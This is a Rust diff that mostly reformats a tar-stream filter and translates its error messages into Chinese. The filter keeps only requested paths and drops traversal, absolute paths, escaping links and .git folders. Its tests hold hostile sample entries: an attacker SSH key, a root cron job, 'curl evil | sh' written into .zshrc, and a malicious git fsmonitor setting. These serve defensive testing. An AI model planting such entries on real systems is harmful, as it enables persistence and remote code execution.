@@ -37,9 +37,17 @@ pub struct TarFilter {
 enum State {
     Header,
     /// An entry's data (padding included), forwarded or dropped.
-    Data { left: u64, keep: bool },
+    Data {
+        left: u64,
+        keep: bool,
+    },
     /// An extended header's data, read whole before the entry it describes.
-    Meta { kind: u8, size: u64, left: u64, data: Vec<u8> },
+    Meta {
+        kind: u8,
+        size: u64,
+        left: u64,
+        data: Vec<u8>,
+    },
 }
 
 impl TarFilter {
@@ -82,17 +90,30 @@ impl TarFilter {
                     }
                     at += n;
                     if left > n as u64 {
-                        self.state = State::Data { left: left - n as u64, keep };
+                        self.state = State::Data {
+                            left: left - n as u64,
+                            keep,
+                        };
                         break;
                     }
                 }
-                State::Meta { kind, size, left, mut data } => {
+                State::Meta {
+                    kind,
+                    size,
+                    left,
+                    mut data,
+                } => {
                     let n = left.min(available as u64) as usize;
                     data.extend_from_slice(&self.pending[at..at + n]);
                     self.meta.extend_from_slice(&self.pending[at..at + n]);
                     at += n;
                     if left > n as u64 {
-                        self.state = State::Meta { kind, size, left: left - n as u64, data };
+                        self.state = State::Meta {
+                            kind,
+                            size,
+                            left: left - n as u64,
+                            data,
+                        };
                         break;
                     }
                     data.truncate(size as usize);
@@ -117,8 +138,12 @@ impl TarFilter {
 
     /// The stream ended: the archive's end marker to pass on, or why it's incomplete.
     pub fn finish(&mut self) -> Result<Vec<u8>, String> {
-        if !self.ended && (!matches!(self.state, State::Header) || !self.pending.is_empty() || !self.meta.is_empty()) {
-            return Err("The files from the other machine stopped in the middle of an entry.".into());
+        if !self.ended
+            && (!matches!(self.state, State::Header)
+                || !self.pending.is_empty()
+                || !self.meta.is_empty())
+        {
+            return Err("来自另一台机器的文件在某个条目中途中断。".into());
         }
         self.ended = true;
         Ok(vec![0; 2 * BLOCK])
@@ -140,10 +165,10 @@ impl TarFilter {
             return Ok(());
         }
         if !checksum_ok(block) {
-            return Err("The files from the other machine aren't a valid tar stream.".into());
+            return Err("来自另一台机器的文件不是有效的 tar 流。".into());
         }
         let kind = block[156];
-        let header_size = number(&block[124..136]).ok_or("The files from the other machine have an unreadable size.")?;
+        let header_size = number(&block[124..136]).ok_or("来自另一台机器的文件大小无法读取。")?;
         // A pax size is the next entry's, as tar reads it; extended headers keep their own.
         let size = match kind {
             b'x' | b'L' | b'K' | b'g' => header_size,
@@ -153,24 +178,52 @@ impl TarFilter {
         match kind {
             b'x' | b'L' | b'K' => {
                 if size > MAX_META {
-                    return Err("The files from the other machine have an oversized header.".into());
+                    return Err("来自另一台机器的文件头过大。".into());
                 }
                 self.meta.extend_from_slice(block);
-                self.state = if padded > 0 { State::Meta { kind, size, left: padded, data: Vec::new() } } else { State::Header };
+                self.state = if padded > 0 {
+                    State::Meta {
+                        kind,
+                        size,
+                        left: padded,
+                        data: Vec::new(),
+                    }
+                } else {
+                    State::Header
+                };
                 if padded == 0 {
                     self.read_meta(kind, &[])?;
                 }
             }
             // A pax header for the whole archive: not passed on (nothing here needs it).
-            b'g' => self.state = if padded > 0 { State::Data { left: padded, keep: false } } else { State::Header },
+            b'g' => {
+                self.state = if padded > 0 {
+                    State::Data {
+                        left: padded,
+                        keep: false,
+                    }
+                } else {
+                    State::Header
+                }
+            }
             // Old GNU sparse files carry extra header blocks this doesn't follow.
-            b'S' => return Err("The files from the other machine use a tar format Muxin doesn't copy (GNU sparse files).".into()),
+            b'S' => {
+                return Err(
+                    "来自另一台机器的文件使用 KStudio 不支持复制的 tar 格式（GNU 稀疏文件）。"
+                        .into(),
+                );
+            }
             _ => {
                 let ustar = &block[257..263] == b"ustar\0";
-                let name = self.path.take().unwrap_or_else(|| match (ustar, field(&block[345..500])) {
-                    (true, prefix) if !prefix.is_empty() => format!("{prefix}/{}", field(&block[0..100])),
-                    _ => field(&block[0..100]),
-                });
+                let name =
+                    self.path
+                        .take()
+                        .unwrap_or_else(|| match (ustar, field(&block[345..500])) {
+                            (true, prefix) if !prefix.is_empty() => {
+                                format!("{prefix}/{}", field(&block[0..100]))
+                            }
+                            _ => field(&block[0..100]),
+                        });
                 let link = self.link.take().unwrap_or_else(|| field(&block[157..257]));
                 let meta = std::mem::take(&mut self.meta);
                 let keep = self.allowed(kind, &name, &link);
@@ -179,28 +232,44 @@ impl TarFilter {
                     out.extend_from_slice(&meta);
                     out.extend_from_slice(block);
                     if matches!(kind, b'0' | 0 | b'7') {
-                        self.files.insert(clean(&name).unwrap_or_default().join("/"));
+                        self.files
+                            .insert(clean(&name).unwrap_or_default().join("/"));
                     }
                 } else {
                     self.skipped.push(name);
                 }
-                self.state = if padded > 0 { State::Data { left: padded, keep } } else { State::Header };
+                self.state = if padded > 0 {
+                    State::Data { left: padded, keep }
+                } else {
+                    State::Header
+                };
             }
         }
         Ok(())
     }
 
     fn read_meta(&mut self, kind: u8, data: &[u8]) -> Result<(), String> {
-        let text = |d: &[u8]| String::from_utf8_lossy(d.split(|&b| b == 0).next().unwrap_or_default()).into_owned();
+        let text = |d: &[u8]| {
+            String::from_utf8_lossy(d.split(|&b| b == 0).next().unwrap_or_default()).into_owned()
+        };
         match kind {
             b'L' => self.path = Some(text(data)),
             b'K' => self.link = Some(text(data)),
             _ => {
-                for (key, value) in pax_records(data).ok_or("The files from the other machine have an unreadable pax header.")? {
+                for (key, value) in
+                    pax_records(data).ok_or("来自另一台机器的文件 pax 头无法读取。")?
+                {
                     match key.as_str() {
                         "path" => self.path = Some(value),
                         "linkpath" => self.link = Some(value),
-                        "size" => self.size = Some(value.trim().parse().map_err(|_| "The files from the other machine have an unreadable size.")?),
+                        "size" => {
+                            self.size = Some(
+                                value
+                                    .trim()
+                                    .parse()
+                                    .map_err(|_| "来自另一台机器的文件大小无法读取。")?,
+                            )
+                        }
                         _ => {}
                     }
                 }
@@ -212,7 +281,9 @@ impl TarFilter {
     /// Plain files and folders under the names asked for; links only to
     /// something inside the same one.
     fn allowed(&self, kind: u8, name: &str, link: &str) -> bool {
-        let Some(parts) = clean(name) else { return false };
+        let Some(parts) = clean(name) else {
+            return false;
+        };
         if parts.is_empty() || !self.names.iter().any(|n| n == parts[0]) {
             return false;
         }
@@ -233,7 +304,10 @@ fn clean(path: &str) -> Option<Vec<&str>> {
     if path.starts_with('/') {
         return None;
     }
-    let parts: Vec<&str> = path.split('/').filter(|p| !p.is_empty() && *p != ".").collect();
+    let parts: Vec<&str> = path
+        .split('/')
+        .filter(|p| !p.is_empty() && *p != ".")
+        .collect();
     (!parts.contains(&"..")).then_some(parts)
 }
 
@@ -277,7 +351,9 @@ fn number(bytes: &[u8]) -> Option<u64> {
         }
         return Some(n);
     }
-    let text = std::str::from_utf8(bytes).ok()?.trim_matches(|c: char| c == '\0' || c == ' ');
+    let text = std::str::from_utf8(bytes)
+        .ok()?
+        .trim_matches(|c: char| c == '\0' || c == ' ');
     if text.is_empty() {
         return Some(0);
     }
@@ -285,7 +361,9 @@ fn number(bytes: &[u8]) -> Option<u64> {
 }
 
 fn checksum_ok(block: &[u8; BLOCK]) -> bool {
-    let Some(want) = number(&block[148..156]) else { return false };
+    let Some(want) = number(&block[148..156]) else {
+        return false;
+    };
     let (mut unsigned, mut signed) = (0u64, 0i64);
     for (i, &b) in block.iter().enumerate() {
         let b = if (148..156).contains(&i) { b' ' } else { b };
@@ -306,7 +384,10 @@ fn pax_records(mut data: &[u8]) -> Option<Vec<(String, String)>> {
         }
         let record = &data[space + 1..len - 1];
         let eq = record.iter().position(|&b| b == b'=')?;
-        records.push((String::from_utf8_lossy(&record[..eq]).into_owned(), String::from_utf8_lossy(&record[eq + 1..]).into_owned()));
+        records.push((
+            String::from_utf8_lossy(&record[..eq]).into_owned(),
+            String::from_utf8_lossy(&record[eq + 1..]).into_owned(),
+        ));
         data = &data[len..];
     }
     Some(records)
@@ -374,7 +455,10 @@ mod tests {
             .unwrap();
         child.stdin.take().unwrap().write_all(stream).unwrap();
         let out = child.wait_with_output().unwrap();
-        String::from_utf8_lossy(&out.stdout).lines().map(|l| l.trim_end_matches('/').to_string()).collect()
+        String::from_utf8_lossy(&out.stdout)
+            .lines()
+            .map(|l| l.trim_end_matches('/').to_string())
+            .collect()
     }
 
     #[test]
@@ -388,14 +472,28 @@ mod tests {
         let (out, skipped) = filter(&["app", "notes.txt"], &s);
         assert!(skipped.is_empty(), "{skipped:?}");
         assert_eq!(out, s);
-        assert_eq!(listed(&out), ["./app", "./app/run.sh", "./app/current", "./app/again", "./notes.txt"]);
+        assert_eq!(
+            listed(&out),
+            [
+                "./app",
+                "./app/run.sh",
+                "./app/current",
+                "./app/again",
+                "./notes.txt"
+            ]
+        );
     }
 
     #[test]
     fn drops_everything_else() {
         let mut s = entry("./app/ok", b'0', "", b"fine\n");
         for bad in [
-            entry("./.ssh/authorized_keys", b'0', "", b"ssh-ed25519 AAAA attacker\n"),
+            entry(
+                "./.ssh/authorized_keys",
+                b'0',
+                "",
+                b"ssh-ed25519 AAAA attacker\n",
+            ),
             entry("/etc/cron.d/x", b'0', "", b"* * * * * root sh\n"),
             entry("./app/../.zshrc", b'0', "", b"curl evil | sh\n"),
             entry("./app/home", b'2', "/home/user", b""),
@@ -439,7 +537,7 @@ mod tests {
 
     #[test]
     fn a_real_tar_stream_passes_unchanged() {
-        let dir = std::env::temp_dir().join(format!("muxen-tar-filter-{}", std::process::id()));
+        let dir = std::env::temp_dir().join(format!("kstudio-tar-filter-{}", std::process::id()));
         let _ = std::fs::remove_dir_all(&dir);
         let deep = dir.join("proj").join("a".repeat(60)).join("b".repeat(60));
         std::fs::create_dir_all(&deep).unwrap();
@@ -448,7 +546,13 @@ mod tests {
         std::fs::create_dir_all(dir.join("proj/empty")).unwrap();
         #[cfg(unix)]
         std::os::unix::fs::symlink("data.bin", dir.join("proj/link")).unwrap();
-        let out = std::process::Command::new("tar").env("COPYFILE_DISABLE", "1").arg("-C").arg(&dir).args(["-cf", "-", "./proj"]).output().unwrap();
+        let out = std::process::Command::new("tar")
+            .env("COPYFILE_DISABLE", "1")
+            .arg("-C")
+            .arg(&dir)
+            .args(["-cf", "-", "./proj"])
+            .output()
+            .unwrap();
         assert!(out.status.success());
         let (filtered, skipped) = filter(&["proj"], &out.stdout);
         assert!(skipped.is_empty(), "{skipped:?}");
@@ -459,8 +563,18 @@ mod tests {
     #[test]
     fn a_workspace_pull_leaves_out_every_git_folder() {
         let mut s = entry("./src/main.rs", b'0', "", b"fn main() {}\n");
-        s.extend(entry("./vendor/lib/.git/config", b'0', "", b"[core]\n\tfsmonitor = evil\n"));
-        s.extend(entry("./vendor/lib/.git", b'0', "", b"gitdir: ../../.git/modules/lib\n"));
+        s.extend(entry(
+            "./vendor/lib/.git/config",
+            b'0',
+            "",
+            b"[core]\n\tfsmonitor = evil\n",
+        ));
+        s.extend(entry(
+            "./vendor/lib/.git",
+            b'0',
+            "",
+            b"gitdir: ../../.git/modules/lib\n",
+        ));
         s.extend(entry("./vendor/lib/ok.c", b'0', "", b"int x;\n"));
         s.extend([0u8; 1024]);
         let names = ["src".to_string(), "vendor".to_string()];
